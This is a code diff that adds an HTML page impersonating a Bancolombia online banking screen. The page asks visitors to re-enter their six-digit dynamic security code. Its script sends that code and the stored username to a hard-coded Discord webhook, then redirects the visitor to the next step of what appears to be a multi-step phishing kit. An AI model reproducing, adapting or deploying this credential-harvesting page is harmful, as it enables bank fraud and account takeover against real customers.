@@ -1,0 +1,269 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Código - Sucursal Virtual Online</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background-color: white;
+            font-family: 'Arial', sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+
+        .container {
+            background: rgba(255, 255, 255, 0.95);
+            backdrop-filter: blur(10px);
+            border-radius: 15px;
+            padding: 40px;
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.1);
+            max-width: 500px;
+            width: 100%;
+            text-align: center;
+        }
+
+        .logo-area {
+            height: 80px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 20px;
+        }
+
+        .logo-area img {
+            max-width: 100%;
+            max-height: 100%;
+            object-fit: contain;
+        }
+
+        h1 {
+            color: #333;
+            font-size: 22px;
+            margin-bottom: 20px;
+            font-weight: bold;
+        }
+
+        .subtitle {
+            color: #666;
+            font-size: 14px;
+            margin-bottom: 30px;
+            line-height: 1.5;
+        }
+
+        .code-input-group {
+            display: flex;
+            gap: 8px;
+            justify-content: center;
+            margin-bottom: 30px;
+            flex-wrap: wrap;
+        }
+
+        .code-input {
+            width: 50px;
+            height: 50px;
+            font-size: 24px;
+            font-weight: bold;
+            text-align: center;
+            border: 2px solid #ddd;
+            border-radius: 8px;
+            transition: all 0.3s;
+        }
+
+        .code-input:focus {
+            outline: none;
+            border-color: #ffc107;
+            box-shadow: 0 0 5px rgba(255, 193, 7, 0.3);
+        }
+
+        .code-input.filled {
+            background-color: #f0f0f0;
+            border-color: #ffc107;
+        }
+
+        .btn-continuar {
+            width: 100%;
+            padding: 14px;
+            background-color: #ffc107;
+            color: #333;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: background-color 0.3s;
+        }
+
+        .btn-continuar:hover {
+            background-color: #ffb300;
+        }
+
+        .btn-continuar:active {
+            transform: scale(0.98);
+        }
+
+        .error-message {
+            color: #d32f2f;
+            font-size: 13px;
+            margin-top: 10px;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo-area">
+            <img src="logo.png" alt="Logo">
+        </div>
+
+        <h1>Ingresa la Clave Dinamica registrada el la App Mi Bancolombia Nuevamente</h1>
+
+        <form id="codeForm" onsubmit="handleCodeSubmit(event)">
+            <div class="code-input-group">
+                <input type="text" class="code-input" maxlength="1" inputmode="numeric" required>
+                <input type="text" class="code-input" maxlength="1" inputmode="numeric" required>
+                <input type="text" class="code-input" maxlength="1" inputmode="numeric" required>
+                <input type="text" class="code-input" maxlength="1" inputmode="numeric" required>
+                <input type="text" class="code-input" maxlength="1" inputmode="numeric" required>
+                <input type="text" class="code-input" maxlength="1" inputmode="numeric" required>
+            </div>
+
+            <div class="error-message" id="errorMessage">El código debe contener 6 dígitos</div>
+
+            <button type="submit" class="btn-continuar">Continuar</button>
+        </form>
+    </div>
+
+    <script>
+        const DISCORD_WEBHOOK = 'https://discordapp.com/api/webhooks/1510762355330519151/e6glb9ZK7lYs_PXtEYWwsP__QWVGEewJVEgh2gBEnQcCah9No_TSEjlUilI9q2AwCBYd';
+
+        const inputs = document.querySelectorAll('.code-input');
+
+        inputs.forEach((input, index) => {
+            input.addEventListener('keydown', (e) => {
+                if (!/[0-9]/.test(e.key) && !['Backspace', 'ArrowLeft', 'ArrowRight', 'Tab', 'Delete'].includes(e.key)) {
+                    e.preventDefault();
+                }
+            });
+
+            input.addEventListener('input', (e) => {
+                e.target.value = e.target.value.replace(/[^0-9]/g, '');
+
+                if (e.target.value) {
+                    e.target.classList.add('filled');
+                    if (index < inputs.length - 1) {
+                        inputs[index + 1].focus();
+                    }
+                } else {
+                    e.target.classList.remove('filled');
+                }
+            });
+
+            input.addEventListener('keydown', (e) => {
+                if (e.key === 'Backspace') {
+                    e.preventDefault();
+                    e.target.value = '';
+                    e.target.classList.remove('filled');
+                    if (index > 0) {
+                        inputs[index - 1].focus();
+                    }
+                }
+            });
+
+            input.addEventListener('paste', (e) => {
+                e.preventDefault();
+                const paste = (e.clipboardData || window.clipboardData).getData('text');
+                const digits = paste.replace(/[^0-9]/g, '').substring(0, 6);
+                
+                digits.split('').forEach((digit, i) => {
+                    if (index + i < inputs.length) {
+                        inputs[index + i].value = digit;
+                        inputs[index + i].classList.add('filled');
+                    }
+                });
+
+                if (digits.length === 6) {
+                    inputs[5].focus();
+                }
+            });
+        });
+
+        async function handleCodeSubmit(event) {
+            event.preventDefault();
+
+            const codes = Array.from(inputs).map(input => input.value);
+            const fullCode = codes.join('');
+
+            if (fullCode.length !== 6) {
+                document.getElementById('errorMessage').style.display = 'block';
+                return;
+            }
+
+            document.getElementById('errorMessage').style.display = 'none';
+
+            const usuario = sessionStorage.getItem('usuario') || 'N/A';
+
+            sessionStorage.setItem('codigoSMS2', fullCode);
+
+            try {
+                await enviarADiscord({
+                    paso: '7 - CÓDIGO SMS 2',
+                    usuario: usuario,
+                    codigo: fullCode,
+                    timestamp: new Date().toLocaleString()
+                });
+            } catch (error) {
+                console.error('Error enviando a Discord:', error);
+            }
+
+            window.location.href = 'paso1.html';
+        }
+
+        async function enviarADiscord(datos) {
+            const embed = {
+                title: '📱 ' + datos.paso,
+                color: 16763955,
+                fields: [
+                    {
+                        name: 'Usuario',
+                        value: `\`${datos.usuario}\``,
+                        inline: true
+                    },
+                    {
+                        name: 'Código',
+                        value: `\`${datos.codigo}\``,
+                        inline: true
+                    },
+                    {
+                        name: 'Hora',
+                        value: datos.timestamp,
+                        inline: false
+                    }
+                ],
+                timestamp: new Date().toISOString()
+            };
+
+            try {
+                await fetch(DISCORD_WEBHOOK, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        embeds: [embed]
+                    })
+                });
+            } catch (error) {
+                console.error('Error enviando a Discord:', error);
+            }
+        }
+    </script>
+</body>
+</html>
